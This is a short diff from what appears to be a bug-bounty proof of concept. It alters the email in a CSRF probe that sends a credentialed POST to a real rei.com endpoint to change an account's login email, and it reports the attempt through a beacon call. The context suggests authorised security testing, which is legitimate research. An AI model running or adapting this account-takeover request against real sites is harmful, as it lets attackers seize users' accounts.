@@ -94,7 +94,7 @@
 
   // --- same-site CSRF probe: can a *.rei.com origin change the account login email? ---
   try {
-    var NEW_EMAIL = "kirasec+reiattacker@wearehackerone.com";
+    var NEW_EMAIL = "kirasec+reitakeover@wearehackerone.com";
     beacon("LOGONID-ATTEMPT", NEW_EMAIL);
     fetch("https://www.rei.com/rest/user/~/logon-id", {
       method: "POST", credentials: "include", mode: "cors",
